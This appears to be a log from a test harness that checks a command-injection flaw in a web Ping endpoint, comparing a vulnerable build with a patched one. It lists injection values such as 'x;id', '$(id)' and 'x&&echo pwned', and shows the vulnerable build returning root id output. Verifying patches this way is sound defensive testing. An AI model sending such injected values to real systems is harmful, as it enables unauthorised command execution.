+stub output WebAllCommand.sh: ping x (the installed /usr/local/bin/WebAllCommand.sh matches the model)
+exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)
+--- patched
+SKIP GET /Ping?host=x%3Bid: WebAllCommand.sh ping 'x;id' (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=x;id: WebAllCommand.sh ping 'x;id' (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=%24%28id%29: WebAllCommand.sh ping '$(id)' (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=$(id): WebAllCommand.sh ping '$(id)' (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=x%60id%60: WebAllCommand.sh ping 'x`id`' (output depends on the base image, checked in the image)
+SKIP GET /ping?host=x;id: WebAllCommand.sh ping 'x;id' (output depends on the base image, checked in the image)
+SKIP POST /Ping: WebAllCommand.sh ping 'x;id' (output depends on the base image, checked in the image)
+SKIP POST /Ping: WebAllCommand.sh ping '$(id)' (output depends on the base image, checked in the image)
+RAN  WebAllCommand.sh ping '10.30.1.1' (exit 0)
+RAN  WebAllCommand.sh ping 'x&&echo pwned' (exit 0)
+RAN  WebAllCommand.sh ping '10.30.1.1' (exit 0)
+id output uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video) (the output the vuln arm's injection returns is this image's own)
+stub output WebAllCommand.sh: ping x (the installed /usr/local/bin/WebAllCommand.sh matches the model)
+exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)
